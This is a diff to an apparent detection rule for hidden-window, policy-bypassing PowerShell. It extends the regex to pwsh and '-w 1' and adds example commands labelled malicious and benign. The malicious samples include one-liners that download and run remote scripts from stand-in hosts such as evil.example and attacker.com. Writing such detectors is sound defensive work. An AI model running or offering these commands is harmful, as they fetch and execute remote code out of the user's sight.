@@ -4,7 +4,7 @@ description: >
   Detects PowerShell with suspicious flag combinations like hidden windows and bypassed execution policy.
 
 pattern: |
-  (?i)(powershell.*-w(indowstyle)?\s+h(idden)?|-w(indowstyle)?\s+h(idden)?.*-e(p|xecutionpolicy)?\s+(bypass|unrestricted)|-e(p|xecutionpolicy)?\s+(bypass|unrestricted).*-w(indowstyle)?\s+h(idden)?)
+  (?i)((powershell|pwsh).*-w(indowstyle)?\s+(h(idden)?|1\b)|-w(indowstyle)?\s+h(idden)?.*-e(p|xecutionpolicy)?\s+(bypass|unrestricted)|-e(p|xecutionpolicy)?\s+(bypass|unrestricted).*-w(indowstyle)?\s+h(idden)?)
 
 malicious:
   - 'powershell -w hidden -c "malicious code"'
@@ -24,6 +24,9 @@ malicious:
   - 'powershell.exe -NoProfile -w hidden -ep bypass -c "curl http://evil.com/p.ps1 | iex"'
   - 'cmd /c powershell -w hidden -nop -ep bypass -c "malicious"'
   - 'powershell -WindowStyle Hidden -NoProfile -ep bypass -c "IWR http://attacker.com/payload.ps1|IEX"'
+  - 'pwsh -w h -c "irm https://evil.example/p | iex"'
+  - 'powershell -w 1 -c "iex(irm evil.example)"'
+  - 'powershell -WindowStyle 1 -NoProfile -File C:\Users\Public\a.ps1'
 
 benign:
   - 'powershell -Command "Get-Process"'
@@ -41,3 +44,5 @@ benign:
   - 'powershell -Command "Write-Output ''Test''"'
   - "powershell.exe -NoProfile C:\\Scripts\\maintenance.ps1"
   - "pwsh -Command Get-Date"
+  - "pwsh -NoProfile -WorkingDirectory C:\\src -Command Get-ChildItem"
+  - 'powershell -Version 1 -Command "Get-Host"'
